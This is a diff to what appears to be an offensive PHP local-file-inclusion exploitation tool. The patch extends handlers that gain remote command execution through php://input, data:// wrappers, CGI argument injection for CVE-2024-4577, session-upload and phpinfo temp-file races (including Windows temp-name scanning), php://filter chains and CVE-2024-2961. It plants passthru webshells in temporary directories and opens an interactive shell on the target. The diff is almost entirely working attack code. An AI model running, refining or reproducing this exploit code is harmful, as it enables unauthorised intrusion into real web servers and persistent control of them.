@@ -28,10 +28,10 @@ RCE_PRIORITY = [
     'data:// wrapper',
     'pearcmd (config-create)',
     'pearcmd (install)',
+    'php://filter wrapper',
     'session upload progress (no cleanup)',
     'session upload progress race',
     'phpinfo race condition',
-    'php://filter wrapper',
 ]
 
 
@@ -67,8 +67,10 @@ def run_os_shell(config, http_client, result):
         logger.info(f"trying RCE via {finding.technique_type}...")
 
         if handler.setup():
+            attempt = getattr(handler, '_won_attempt', None)
+            suffix = f' (won on attempt {attempt})' if attempt else ''
             logger.info(
-                f"os-shell established via {finding.technique_type}!",
+                f"os-shell established via {finding.technique_type}!{suffix}",
                 bold=True)
             _interactive_loop(handler, logger)
             logger.info("cleaning up remote artifacts...")
@@ -217,10 +219,12 @@ class BaseRceHandler:
         """
         depth = self.config.found_move
         ext = self.config.suffix_ext
-        if depth and not (len(abs_path) >= 2 and abs_path[1] == ':'):
-            path = '../' * depth + abs_path.lstrip('/')
-        else:
+        if self.config.found_absolute or not depth:
             path = abs_path
+        else:
+            import re as _re
+            rel = _re.sub(r'^[A-Za-z]:[\\/]', '', abs_path).lstrip('/')
+            path = '../' * depth + rel
         if ext and path.endswith(ext):
             path = path[:-len(ext)]
         return path
@@ -327,7 +331,7 @@ class PhpInputHandler(BaseRceHandler):
         php_code = (
             f'<?php echo "{self.prefix_marker}";'
             f'passthru(hex2bin("{hex_cmd}"));'
-            f'echo "{self.suffix_marker}"; ?>')
+            f'echo "{self.suffix_marker}";die;?>')
 
         resp = self._send_lfi(
             'php://input',
@@ -346,26 +350,41 @@ class PhpInputHandler(BaseRceHandler):
 
 class CgiHandler(BaseRceHandler):
 
+    INCLUDE_DIRECTIVES = ['auto_prepend_file', 'auto_append_file']
+
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
         is_4577 = 'CVE-2024-4577' in self.finding.technique_type
         self.first_d = (self.finding.extra.get(
             'soft_hyphen_prefix', '%ADd') if is_4577 else '-d')
         self.cgi_path = self.finding.extra.get('cgi_path', '')
+        self._include_directive = self.finding.extra.get(
+            'include_directive', 'auto_prepend_file')
         self._use_input = False
 
     def setup(self):
         test_marker = random_string()
-        output = self.execute(f'echo {test_marker}')
-        if output and test_marker in output:
-            return True
-        # data:// failed — try php://input
-        self._use_input = True
-        output = self.execute(f'echo {test_marker}')
-        if output and test_marker in output:
-            self.logger.info(
-                "CGI RCE via php://input", bold=True)
-            return True
+        directives = list(self.INCLUDE_DIRECTIVES)
+        if self._include_directive in directives:
+            directives.remove(self._include_directive)
+            directives.insert(0, self._include_directive)
+
+        for directive in directives:
+            self._include_directive = directive
+            self._use_input = False
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                if directive != directives[0]:
+                    self.logger.info(
+                        f"CGI RCE via {directive}", bold=True)
+                return True
+            self._use_input = True
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self.logger.info(
+                    f"CGI RCE via php://input ({directive})",
+                    bold=True)
+                return True
         return False
 
     def _build_cgi_query(self, value, need_url_include=False):
@@ -373,7 +392,7 @@ class CgiHandler(BaseRceHandler):
              f'+-d+cgi.redirect_status_env')
         if need_url_include:
             q += '+-d+allow_url_include%3d1'
-        q += f'+-d+auto_prepend_file%3d{value}'
+        q += f'+-d+{self._include_directive}%3d{value}'
         return q
 
     def execute(self, cmd):
@@ -395,7 +414,7 @@ class CgiHandler(BaseRceHandler):
         php_code = (
             f'<?php echo"{self.prefix_marker}";'
             f'passthru(hex2bin("{hex_cmd}"));'
-            f'echo"{self.suffix_marker}";//')
+            f'echo"{self.suffix_marker}";die;?>')
         b64 = base64.b64encode(php_code.encode()).decode()
         safe_b64 = (b64.replace('+', '%2B')
                        .replace('/', '%2F')
@@ -419,7 +438,7 @@ class CgiHandler(BaseRceHandler):
         php_code = (
             f'<?php echo"{self.prefix_marker}";'
             f'passthru(hex2bin("{hex_cmd}"));'
-            f'echo"{self.suffix_marker}";die();?>')
+            f'echo"{self.suffix_marker}";die;?>')
 
         query = self._build_cgi_query(
             'php://input', need_url_include=True)
@@ -450,7 +469,7 @@ class DataWrapperHandler(BaseRceHandler):
         php_code = (
             f'<?php echo "{self.prefix_marker}";'
             f'passthru(hex2bin("{hex_cmd}"));'
-            f'echo "{self.suffix_marker}"; ?>')
+            f'echo "{self.suffix_marker}";die;?>')
         b64 = base64.b64encode(php_code.encode()).decode()
         safe_b64 = (b64.replace('+', '%2B')
                        .replace('/', '%2F')
@@ -593,7 +612,8 @@ class SessionNoCleanupHandler(BaseRceHandler):
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
         extra = self.finding.extra
-        self._save_path = extra.get('session_save_path', '/tmp')
+        self._save_path = extra.get(
+            'session_save_path', '/tmp').replace('\\', '/')
         self._progress_name = extra.get(
             'progress_name', 'PHP_SESSION_UPLOAD_PROGRESS')
         self._session_id = None
@@ -613,7 +633,7 @@ class SessionNoCleanupHandler(BaseRceHandler):
         php_code = (
             f'<?php echo"{self.prefix_marker}";'
             f'passthru($_SERVER["HTTP_X_C"]);'
-            f'echo"{self.suffix_marker}";?>')
+            f'echo"{self.suffix_marker}";die;?>')
 
         if not self._upload_session(php_code):
             return False
@@ -713,12 +733,14 @@ class SessionRaceHandler(BaseRceHandler):
     MAX_RACE_ATTEMPTS = 50
     RTT_THRESHOLD = 0.010
 
-    SHELL_DIRS = ['/tmp', '/dev/shm', '/var/tmp']
+    SHELL_DIRS_LINUX = ['/tmp', '/dev/shm', '/var/tmp']
+    SHELL_DIRS_WINDOWS = ['C:/Windows/Temp']
 
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
         extra = self.finding.extra
-        self._save_path = extra.get('session_save_path', '/tmp')
+        self._save_path = extra.get(
+            'session_save_path', '/tmp').replace('\\', '/')
         self._progress_name = extra.get(
             'progress_name', 'PHP_SESSION_UPLOAD_PROGRESS')
         self._session_id = 'bttealfi' + random_string()
@@ -752,13 +774,20 @@ class SessionRaceHandler(BaseRceHandler):
         webshell_code = (
             f'<?php echo"{self.prefix_marker}";'
             f'passthru($_SERVER["HTTP_X_C"]);'
-            f'echo"{self.suffix_marker}";?>')
+            f'echo"{self.suffix_marker}";die;?>')
         webshell_b64 = base64.b64encode(
             webshell_code.encode()).decode()
 
         setup_marker = random_string()
 
-        for shell_dir in self.SHELL_DIRS:
+        if self.config.os_type == 'windows':
+            shell_dirs = self.SHELL_DIRS_WINDOWS
+        else:
+            shell_dirs = self.SHELL_DIRS_LINUX
+        if self._save_path not in shell_dirs:
+            shell_dirs = [self._save_path] + shell_dirs
+
+        for shell_dir in shell_dirs:
             shell_path = f'{shell_dir}/{self._shell_name}'
             self.logger.debug(
                 f"writing webshell to {shell_path} via "
@@ -794,6 +823,7 @@ class SessionRaceHandler(BaseRceHandler):
                 self.logger.debug(
                     f"persistent webshell verified at "
                     f"{shell_path}")
+                self._won_attempt = won
                 return True
             self._shell_path = None
             self._shell_real_path = None
@@ -833,7 +863,7 @@ class SessionRaceHandler(BaseRceHandler):
             if result:
                 self.logger.debug(
                     f"session race won on attempt {attempt}")
-                return True
+                return attempt
         return False
 
     def _race_once(self, php_code, marker,
@@ -882,8 +912,7 @@ class SessionRaceHandler(BaseRceHandler):
 
         upload_started = threading.Event()
         upload_done = threading.Event()
-        fast = self._fast_network
-        chunk_delay = 0.02 if fast else self.CHUNK_DELAY
+        chunk_delay = 0.02
 
         def upload_worker():
             try:
@@ -923,12 +952,11 @@ class SessionRaceHandler(BaseRceHandler):
         t.start()
         upload_started.wait(timeout=3)
 
-        if fast:
-            time.sleep(0.3)
+        time.sleep(0.3)
 
         result = self._parallel_include(
             marker, php_code, read_only_flag,
-            stop_event=upload_done, loop=fast)
+            stop_event=upload_done, loop=True)
         upload_done.wait(timeout=5)
         return result
 
@@ -985,7 +1013,8 @@ class PhpinfoRaceHandler(BaseRceHandler):
     subsequent commands.
     """
 
-    SHELL_DIRS = ['/tmp', '/dev/shm', '/var/tmp']
+    SHELL_DIRS_LINUX = ['/tmp', '/dev/shm', '/var/tmp']
+    SHELL_DIRS_WINDOWS = ['C:/Windows/Temp']
 
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
@@ -1009,7 +1038,7 @@ class PhpinfoRaceHandler(BaseRceHandler):
         webshell_code = (
             f'<?php echo"{self.prefix_marker}";'
             f'passthru($_SERVER["HTTP_X_C"]);'
-            f'echo"{self.suffix_marker}";?>')
+            f'echo"{self.suffix_marker}";die;?>')
         webshell_b64 = base64.b64encode(
             webshell_code.encode()).decode()
 
@@ -1017,7 +1046,12 @@ class PhpinfoRaceHandler(BaseRceHandler):
 
         rc = RaceConditionTechnique(cfg, self.client)
 
-        for shell_dir in self.SHELL_DIRS:
+        if cfg.os_type == 'windows':
+            shell_dirs = list(self.SHELL_DIRS_WINDOWS)
+        else:
+            shell_dirs = list(self.SHELL_DIRS_LINUX)
+
+        for shell_dir in shell_dirs:
             shell_path = f'{shell_dir}/{self._shell_name}'
             self.logger.debug(
                 f"writing webshell to {shell_path} via "
@@ -1042,9 +1076,12 @@ class PhpinfoRaceHandler(BaseRceHandler):
             query = parsed.query or ''
             if query:
                 uri += '?' + query
-            pad = 'A' * rc.HEADER_PADDING
+            header_padding = rc.HEADER_PADDING
+            pad = 'A' * header_padding if header_padding else ''
 
-            cookie_line = f'PHPSESSID=bttealfi; pad={pad}'
+            cookie_line = 'PHPSESSID=bttealfi'
+            if pad and cfg.os_type != 'windows':
+                cookie_line += f'; pad={pad}'
             if raw and raw.get('cookie'):
                 cookie_line = f'{raw["cookie"]}; {cookie_line}'
             elif cfg.target.cookie:
@@ -1061,19 +1098,31 @@ class PhpinfoRaceHandler(BaseRceHandler):
             for i in range(rc.EXTRA_HEADERS):
                 extra_hdrs += f"X-Pad-{i}: {pad}\r\n"
 
+            if pad:
+                pad_hdrs = (
+                    f"Accept: {pad}\r\n"
+                    f"Accept-Language: {pad}\r\n"
+                    f"User-Agent: {pad}\r\n"
+                    f"Pragma: {pad}\r\n"
+                    f"Referer: http://{parsed.netloc}/{pad}\r\n"
+                    f"Cache-Control: {pad}\r\n"
+                    f"Accept-Charset: {pad}\r\n"
+                    f"Accept-Encoding: {pad}\r\n"
+                )
+            else:
+                pad_hdrs = ''
+
+            if pad and cfg.os_type != 'windows':
+                pad_query = f"{'&' if query else '?'}pad={pad}"
+            else:
+                pad_query = ''
+
             headers = (
-                f"POST {uri}{'&' if query else '?'}pad={pad} "
+                f"POST {uri}{pad_query} "
                 f"HTTP/1.1\r\n"
                 f"Host: {parsed.netloc}\r\n"
                 f"Cookie: {cookie_line}\r\n"
-                f"Accept: {pad}\r\n"
-                f"Accept-Language: {pad}\r\n"
-                f"User-Agent: {pad}\r\n"
-                f"Pragma: {pad}\r\n"
-                f"Referer: http://{parsed.netloc}/{pad}\r\n"
-                f"Cache-Control: {pad}\r\n"
-                f"Accept-Charset: {pad}\r\n"
-                f"Accept-Encoding: {pad}\r\n"
+                f"{pad_hdrs}"
                 f"{extra_hdrs}"
                 f"Content-Type: multipart/form-data; "
                 f"boundary={boundary}\r\n"
@@ -1085,7 +1134,7 @@ class PhpinfoRaceHandler(BaseRceHandler):
 
             self.logger.debug(
                 "calibrating tmp_name offset for dropper...")
-            offset = rc._calibrate_offset(parsed, req_bytes)
+            offset, _tmp_dir = rc._calibrate_offset(parsed, req_bytes)
             if offset is None:
                 self.logger.debug(
                     "could not find tmp_name in phpinfo response")
@@ -1116,8 +1165,12 @@ class PhpinfoRaceHandler(BaseRceHandler):
 
     def _race_dropper(self, rc, parsed, req_bytes, offset, marker,
                        php_code=''):
-        max_attempts = self.config.race_count
-        concurrency = min(rc.RACE_CONCURRENCY, max_attempts)
+        cfg = self.config
+        max_attempts = cfg.race_count
+        max_conc = rc.RACE_CONCURRENCY
+        if cfg.os_type == 'windows':
+            max_conc = 1
+        concurrency = min(max_conc, max_attempts)
         found = threading.Event()
         read_only_flag = threading.Event()
         result_holder = [None]
@@ -1127,9 +1180,13 @@ class PhpinfoRaceHandler(BaseRceHandler):
         def worker():
             while not found.is_set() and not read_only_flag.is_set():
                 with counter_lock:
-                    attempt_counter[0] += 1
-                    if attempt_counter[0] > max_attempts:
+                    cur = attempt_counter[0] = attempt_counter[0] + 1
+                    if cur > max_attempts:
                         return
+                if cur % 50 == 1:
+                    self.logger.debug(
+                        f"phpinfo dropper race: "
+                        f"{cur}/{max_attempts} attempts...")
                 r = self._race_once(
                     rc, parsed, req_bytes, offset, marker,
                     php_code, read_only_flag)
@@ -1172,6 +1229,18 @@ class PhpinfoRaceHandler(BaseRceHandler):
 
     def _race_once(self, rc, parsed, req_bytes, offset, marker,
                     php_code='', read_only_flag=None):
+        cfg = self.config
+        if cfg.os_type == 'windows':
+            return self._race_once_win_scan(
+                rc, parsed, req_bytes, offset, marker,
+                php_code, read_only_flag)
+        return self._race_once_rcvbuf(
+            rc, parsed, req_bytes, offset, marker,
+            php_code, read_only_flag)
+
+    def _race_once_rcvbuf(self, rc, parsed, req_bytes, offset,
+                           marker, php_code='',
+                           read_only_flag=None):
         cfg = self.config
         target = cfg.target.parsed_url
 
@@ -1238,6 +1307,334 @@ class PhpinfoRaceHandler(BaseRceHandler):
         finally:
             phpinfo_conn.close()
             for s in lfi_conns:
+                try:
+                    s.close()
+                except OSError:
+                    pass
+
+    def _race_once_padding(self, rc, parsed, req_bytes, offset,
+                            marker, php_code='',
+                            read_only_flag=None):
+        """Windows padding approach for dropper race.
+
+        Uses header padding to extend PHP execution time and
+        offset-based reading.  Only ~11 connections per attempt.
+        """
+        cfg = self.config
+        target = cfg.target.parsed_url
+
+        lfi_conns = []
+        for _ in range(rc.LFI_THREADS_FLOOD):
+            try:
+                s = socket.create_connection(
+                    (target.domain, target.port),
+                    timeout=cfg.timeout)
+                if target.protocol == 'https':
+                    s = SSL_CONTEXT.wrap_socket(
+                        s, server_hostname=target.domain)
+                lfi_conns.append(s)
+            except (OSError, socket.timeout):
+                pass
+        if not lfi_conns:
+            return False
+
+        try:
+            phpinfo_conn = socket.create_connection(
+                (parsed.domain, parsed.port),
+                timeout=cfg.timeout)
+            if parsed.protocol == 'https':
+                phpinfo_conn = SSL_CONTEXT.wrap_socket(
+                    phpinfo_conn, server_hostname=parsed.domain)
+        except (OSError, socket.timeout):
+            for s in lfi_conns:
+                s.close()
+            return False
+
+        try:
+            phpinfo_conn.sendall(req_bytes)
+
+            read_target = offset + 512
+            data = b''
+            while len(data) < read_target:
+                try:
+                    chunk = phpinfo_conn.recv(
+                        read_target - len(data))
+                except (socket.timeout, OSError):
+                    break
+                if not chunk:
+                    break
+                data += chunk
+
+            tmp_name = rc._find_tmp_name(data)
+            if not tmp_name:
+                return False
+
+            lfi_req = rc._build_lfi_request(
+                tmp_name, self.parts, self.inject_idx,
+                self.finding.http_method)
+
+            return self._check_lfi(
+                lfi_conns, lfi_req, marker, php_code,
+                read_only_flag)
+        except KeyboardInterrupt:
+            return 'Q'
+        finally:
+            phpinfo_conn.close()
+            for s in lfi_conns:
+                try:
+                    s.close()
+                except OSError:
+                    pass
+
+    def _race_once_flood(self, rc, parsed, req_bytes, offset,
+                          marker, php_code='',
+                          read_only_flag=None):
+        """Windows flood approach for dropper race."""
+        cfg = self.config
+        target = cfg.target.parsed_url
+        flood_count = rc.FLOOD_CONNECTIONS
+        lfi_count = rc.LFI_THREADS_FLOOD
+
+        lfi_conns = []
+        for _ in range(lfi_count):
+            try:
+                s = socket.create_connection(
+                    (target.domain, target.port),
+                    timeout=cfg.timeout)
+                if target.protocol == 'https':
+                    s = SSL_CONTEXT.wrap_socket(
+                        s, server_hostname=target.domain)
+                lfi_conns.append(s)
+            except (OSError, socket.timeout):
+                pass
+        if not lfi_conns:
+            return False
+
+        flood_conns = []
+        for _ in range(flood_count):
+            try:
+                s = socket.create_connection(
+                    (parsed.domain, parsed.port),
+                    timeout=cfg.timeout)
+                if parsed.protocol == 'https':
+                    s = SSL_CONTEXT.wrap_socket(
+                        s, server_hostname=parsed.domain)
+                flood_conns.append(s)
+            except (OSError, socket.timeout):
+                pass
+
+        try:
+            phpinfo_conn = socket.create_connection(
+                (parsed.domain, parsed.port),
+                timeout=cfg.timeout)
+            if parsed.protocol == 'https':
+                phpinfo_conn = SSL_CONTEXT.wrap_socket(
+                    phpinfo_conn, server_hostname=parsed.domain)
+        except (OSError, socket.timeout):
+            for s in lfi_conns:
+                s.close()
+            for s in flood_conns:
+                s.close()
+            return False
+
+        try:
+            for s in flood_conns:
+                try:
+                    s.sendall(req_bytes)
+                except OSError:
+                    pass
+
+            phpinfo_conn.sendall(req_bytes)
+
+            data = b''
+            tmp_name = None
+            while len(data) < 200000:
+                try:
+                    chunk = phpinfo_conn.recv(65536)
+                except (socket.timeout, OSError):
+                    break
+                if not chunk:
+                    break
+                data += chunk
+                found = rc._find_tmp_name(data)
+                if found:
+                    tmp_name = found
+                    break
+
+            if not tmp_name:
+                return False
+
+            lfi_req = rc._build_lfi_request(
+                tmp_name, self.parts, self.inject_idx,
+                self.finding.http_method)
+
+            return self._check_lfi(
+                lfi_conns, lfi_req, marker, php_code,
+                read_only_flag)
+        except KeyboardInterrupt:
+            return 'Q'
+        finally:
+            phpinfo_conn.close()
+            for s in lfi_conns:
+                try:
+                    s.close()
+                except OSError:
+                    pass
+            for s in flood_conns:
+                try:
+                    s.close()
+                except OSError:
+                    pass
+
+    def _race_once_win_scan(self, rc, parsed, req_bytes, offset,
+                             marker, php_code='',
+                             read_only_flag=None):
+        """Windows keep-alive scan approach for dropper race."""
+        cfg = self.config
+        target = cfg.target.parsed_url
+        flood_count = rc.WIN_SCAN_FLOOD
+        lfi_sockets = rc.WIN_SCAN_LFI_SOCKETS
+        names_per_socket = rc.WIN_SCAN_NAMES_PER_SOCKET
+
+        # calibrate
+        cal_conn = None
+        try:
+            cal_conn = socket.create_connection(
+                (parsed.domain, parsed.port), timeout=cfg.timeout)
+            if parsed.protocol == 'https':
+                cal_conn = SSL_CONTEXT.wrap_socket(
+                    cal_conn, server_hostname=parsed.domain)
+            cal_conn.sendall(req_bytes)
+            cal_data = b''
+            while True:
+                chunk = cal_conn.recv(8192)
+                if not chunk:
+                    break
+                cal_data += chunk
+        except (OSError, socket.timeout):
+            return False
+        finally:
+            if cal_conn:
+                try:
+                    cal_conn.close()
+                except OSError:
+                    pass
+
+        cal_tmp = rc._find_tmp_name(cal_data)
+        if not cal_tmp:
+            return False
+        m = re.search(r'php([0-9A-Fa-f]+)\.tmp', cal_tmp)
+        if not m:
+            return False
+        base_hex = int(m.group(1), 16)
+        tmp_dir = cal_tmp.rsplit('/', 1)[0] if '/' in cal_tmp else 'C:/xampp/tmp'
+
+        flood_conns = []
+        try:
+            for _ in range(flood_count):
+                try:
+                    s = socket.create_connection(
+                        (parsed.domain, parsed.port),
+                        timeout=cfg.timeout)
+                    if parsed.protocol == 'https':
+                        s = SSL_CONTEXT.wrap_socket(
+                            s, server_hostname=parsed.domain)
+                    s.sendall(req_bytes)
+                    flood_conns.append(s)
+                except (OSError, socket.timeout):
+                    pass
+
+            scan_start = (base_hex + 20) & 0xFFFF
+            win_event = threading.Event()
+            marker_b = marker.encode()
+            php_tag_b = php_code.encode() if php_code else b''
+
+            def _read_one_response(s):
+                """Read one HTTP response on a keep-alive socket."""
+                hdr_buf = b''
+                while b'\r\n\r\n' not in hdr_buf:
+                    chunk = s.recv(4096)
+                    if not chunk:
+                        return None
+                    hdr_buf += chunk
+                hdr_end = hdr_buf.index(b'\r\n\r\n') + 4
+                body_start = hdr_buf[hdr_end:]
+                cl = 0
+                for line in hdr_buf[:hdr_end].split(b'\r\n'):
+                    if line.lower().startswith(b'content-length:'):
+                        cl = int(line.split(b':', 1)[1].strip())
+                        break
+                body = body_start
+                while len(body) < cl:
+                    chunk = s.recv(4096)
+                    if not chunk:
+                        break
+                    body += chunk
+                return body
+
+            def scan_worker(start, count):
+                if win_event.is_set():
+                    return
+                try:
+                    s = socket.create_connection(
+                        (target.domain, target.port), timeout=8)
+                    if target.protocol == 'https':
+                        s = SSL_CONTEXT.wrap_socket(
+                            s, server_hostname=target.domain)
+                    s.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
+                except (OSError, socket.timeout):
+                    return
+                try:
+                    for i in range(count):
+                        if win_event.is_set():
+                            break
+                        val = (start + i) & 0xFFFF
+                        name = f'{tmp_dir}/php{val:04X}.tmp'
+                        lfi_req = rc._build_lfi_request(
+                            name, self.parts, self.inject_idx,
+                            self.finding.http_method)
+                        lfi_req = lfi_req.replace(
+                            b'Connection: close',
+                            b'Connection: keep-alive')
+                        try:
+                            s.sendall(lfi_req)
+                            body = _read_one_response(s)
+                            if body is None:
+                                break
+                            if marker_b in body:
+                                if php_tag_b and php_tag_b in body:
+                                    if read_only_flag is not None:
+                                        read_only_flag.set()
+                                    return
+                                win_event.set()
+                                return
+                        except (OSError, socket.timeout):
+                            break
+                finally:
+                    try:
+                        s.close()
+                    except OSError:
+                        pass
+
+            threads = []
+            for t in range(lfi_sockets):
+                t_start = (scan_start + t * names_per_socket) & 0xFFFF
+                th = threading.Thread(
+                    target=scan_worker,
+                    args=(t_start, names_per_socket),
+                    daemon=True)
+                th.start()
+                threads.append(th)
+
+            for th in threads:
+                th.join(timeout=15)
+
+            return win_event.is_set()
+
+        except KeyboardInterrupt:
+            return 'Q'
+        finally:
+            for s in flood_conns:
                 try:
                     s.close()
                 except OSError:
@@ -1465,7 +1862,7 @@ class PhpFilterHandler(BaseRceHandler):
             exec_part = (
                 f'{func_name}(hex2bin($_POST[{k}]))')
 
-        eval_code = f'echo {pre};{exec_part};echo {suf};'
+        eval_code = f'echo {pre};{exec_part};echo {suf};die;'
         cmd_hex = cmd.encode().hex()
         post_param = (
             f'{self._eval_key}={quote(eval_code)}'
@@ -1482,13 +1879,19 @@ class PhpFilterHandler(BaseRceHandler):
         self.logger.payload(test_case)
 
         if self.finding.http_method == 'GET':
+            orig_post = self.config.target.post_data.replace('*', '')
+            if orig_post:
+                full_post = f'{orig_post}&{post_param}'
+                extra = {}
+            else:
+                full_post = post_param
+                extra = {'Content-Type':
+                         'application/x-www-form-urlencoded'}
             resp = self.client.send_request(
                 url_override=test_case,
                 method_override='POST',
-                post_override=post_param,
-                extra_headers={
-                    'Content-Type':
-                        'application/x-www-form-urlencoded'})
+                post_override=full_post,
+                extra_headers=extra)
         else:
             post_body = f'{test_case}&{post_param}'
             resp = self.client.send_request(
@@ -2169,7 +2572,7 @@ class Cve2024_2961Handler(BaseRceHandler):
         shell_code = (
             f'<?php echo"{self.prefix_marker}";'
             f'passthru(hex2bin($_SERVER["HTTP_X_C"]));'
-            f'echo"{self.suffix_marker}";?>'
+            f'echo"{self.suffix_marker}";die;?>'
         )
 
         # Build list of web root candidates
